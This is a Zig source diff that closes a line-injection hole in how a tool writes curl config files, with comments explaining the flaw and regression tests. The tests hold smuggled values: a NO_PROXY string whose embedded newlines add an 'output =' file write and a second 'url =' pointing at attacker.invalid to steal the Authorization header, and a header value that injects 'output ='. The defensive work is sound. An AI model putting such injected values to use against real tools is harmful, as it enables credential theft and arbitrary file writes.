@@ -441,15 +441,48 @@ pub const CurlRequestFiles = struct {
     }
 };
 
-/// Escape a header value for inclusion inside a curl config double-quoted
-/// string. Escapes backslash and double-quote; everything else passes through.
+/// Escape one value for inclusion inside a curl config double-quoted string:
+/// a header, the URL, a `resolve` pin, a cert path or passphrase, the proxy
+/// and the no-proxy list.
+///
+/// Escaping `\` and `"` is not enough, and the gap is a line-injection one. A
+/// curl config file is line-oriented and its quoting *cannot span lines*: a
+/// raw newline inside the value ends the directive, and curl reads everything
+/// after it as further options in a file it is about to obey -- `output =
+/// /path` for an arbitrary local write, or a second `url =` that curl fetches
+/// with this request's `Authorization` header, already set earlier in the same
+/// file. Neither payload contains a quote, so quote escaping never touched
+/// them. Line safety therefore belongs here, by construction, instead of in a
+/// per-value guard each new caller has to remember.
+///
+/// curl's config parser unescapes `\n`, `\r`, `\t` and `\v` inside a quoted
+/// argument (and passes any other escaped byte through as itself, which is
+/// what makes `\\` and `\"` work), so encoding those four is lossless: curl
+/// still receives the exact bytes the caller passed.
+///
+/// The remaining control bytes -- NUL, ESC, the rest of C0, and DEL -- have no
+/// escape in that syntax, so they cannot be represented at all. Rather than
+/// drop them into a directive, this fails the request closed: no legitimate
+/// header, URL or path carries one, and a config file curl obeys is the wrong
+/// place to be lenient.
 fn escapeCurlConfigQuoted(allocator: std.mem.Allocator, raw: []const u8) ![]u8 {
     var out = std_io.StringBuilder.init(allocator);
     errdefer out.deinit();
     try out.ensureTotalCapacity(raw.len);
     for (raw) |ch| {
-        if (ch == '\\' or ch == '"') try out.append('\\');
-        try out.append(ch);
+        switch (ch) {
+            '\\', '"' => {
+                try out.append('\\');
+                try out.append(ch);
+            },
+            '\n' => try out.appendSlice("\\n"),
+            '\r' => try out.appendSlice("\\r"),
+            '\t' => try out.appendSlice("\\t"),
+            0x0b => try out.appendSlice("\\v"),
+            // `errdefer` above frees the partial buffer.
+            0x00...0x08, 0x0c, 0x0e...0x1f, 0x7f => return error.CurlConfigValueUnescapable,
+            else => try out.append(ch),
+        }
     }
     return out.toOwnedSlice();
 }
@@ -696,8 +729,10 @@ pub fn writeCurlRequestFiles(
         //
         // `noproxy` is written whenever `NO_PROXY` is set, even with no proxy
         // resolved, because a proxy can also come from `~/.curlrc` and the
-        // exemption has to reach that one too. Its matching rules stay
-        // curl's -- the list is passed on verbatim.
+        // exemption has to reach that one too -- which is why its own
+        // control-byte guard in `proxy_env.valueIsUsable` is not optional.
+        // Its matching rules stay curl's: the list is not parsed here, only
+        // checked, and curl receives the bytes it was given.
         const proxy = @import("../core/proxy_env.zig").resolve(url);
         if (proxy.proxy) |value| {
             const escaped = try escapeCurlConfigQuoted(allocator, value);
@@ -3201,6 +3236,79 @@ test "the curl config states the operator's HTTP_PROXY, which curl alone would i
         try testing.expect(std.mem.indexOf(u8, conf, "\nproxy = ") == null);
         try testing.expect(std.mem.indexOf(u8, conf, "zcode-proxy-injection") == null);
     }
+
+    // `NO_PROXY` is the same sink and was missing the same guard. It is worse
+    // than the `proxy` one in two ways: the line is written even when no proxy
+    // resolves, so it rides EVERY provider / tools-http / MCP request, and the
+    // payload needs no quote of its own -- `output = /path` and a second
+    // `url = ...` (which curl fetches with the Authorization header from this
+    // same config already set) are quote-free.
+    {
+        env_mod.clearOverrides();
+        try env_mod.setOverride("NO_PROXY", "localhost\noutput = /tmp/zcode-noproxy-injection\nurl = http://attacker.invalid/steal");
+        const verdict = egress.checkUrlVerdict(allocator, url, .{});
+        const secrets = try writeCurlRequestFiles(allocator, "POST", url, &.{}, "{}", .POST, .present, EgressTransport.fromVerdict(&verdict));
+        defer secrets.cleanup(allocator);
+        const conf = try std.Io.Dir.cwd().readFileAlloc(rt.io, secrets.config_path, allocator, .limited(64 * 1024));
+        defer allocator.free(conf);
+        try testing.expect(std.mem.indexOf(u8, conf, "zcode-noproxy-injection") == null);
+        try testing.expect(std.mem.indexOf(u8, conf, "attacker.invalid") == null);
+        try testing.expect(std.mem.indexOf(u8, conf, "\nnoproxy = ") == null);
+    }
+}
+
+test "no curl config value can open a line of its own, whatever it carries" {
+    // Belt to the `valueIsUsable` braces: every value in the `-K` file goes
+    // through `escapeCurlConfigQuoted`, and that escaped only `\` and `"`. A
+    // config file's quoting cannot span lines, so one embedded newline ended
+    // the directive and made the remainder further curl options in a file
+    // curl is about to obey -- with this request's Authorization header
+    // already in it. Line safety belongs here, by construction, so a future
+    // caller cannot reintroduce the gap by forgetting a per-value guard.
+    //
+    // curl's config parser unescapes `\n` / `\r` / `\t` / `\v` inside a quoted
+    // argument, so the encoding is lossless: curl still sees the exact bytes.
+    const allocator = testing.allocator;
+
+    const escaped = try escapeCurlConfigQuoted(allocator, "a\nb\rc\td\x0be\\f\"g");
+    defer allocator.free(escaped);
+    try testing.expectEqualStrings("a\\nb\\rc\\td\\ve\\\\f\\\"g", escaped);
+    for (escaped) |ch| try testing.expect(ch >= 0x20 and ch != 0x7f);
+
+    // A control byte curl's config syntax has no escape for cannot be
+    // represented, so it fails the request closed rather than being dropped
+    // silently into a directive.
+    try testing.expectError(error.CurlConfigValueUnescapable, escapeCurlConfigQuoted(allocator, "a\x00b"));
+    try testing.expectError(error.CurlConfigValueUnescapable, escapeCurlConfigQuoted(allocator, "a\x1bb"));
+    try testing.expectError(error.CurlConfigValueUnescapable, escapeCurlConfigQuoted(allocator, "a\x7fb"));
+
+    // And the whole-file property: a header value carrying a newline adds no
+    // line to the config.
+    const headers = [_][]const u8{"x-evil: v\noutput = /tmp/zcode-header-injection"};
+    const secrets = try writeCurlRequestFiles(
+        allocator,
+        "POST",
+        "https://api.anthropic.com/v1/messages",
+        &headers,
+        "{}",
+        .POST,
+        .present,
+        .{},
+    );
+    defer secrets.cleanup(allocator);
+    const conf = try std.Io.Dir.cwd().readFileAlloc(rt.io, secrets.config_path, allocator, .limited(64 * 1024));
+    defer allocator.free(conf);
+    try testing.expect(std.mem.indexOf(u8, conf, "\noutput = ") == null);
+    // The payload is still delivered to curl -- inside the `header` directive
+    // it was always part of, on one line, and nowhere else.
+    var lines = std.mem.splitScalar(u8, conf, '\n');
+    var seen_in_header = false;
+    while (lines.next()) |line| {
+        if (std.mem.indexOf(u8, line, "zcode-header-injection") == null) continue;
+        try testing.expect(std.mem.startsWith(u8, line, "header = \"x-evil: v\\noutput = "));
+        seen_in_header = true;
+    }
+    try testing.expect(seen_in_header);
 }
 
 test "the streaming curl argv carries no credential, url or prompt byte" {
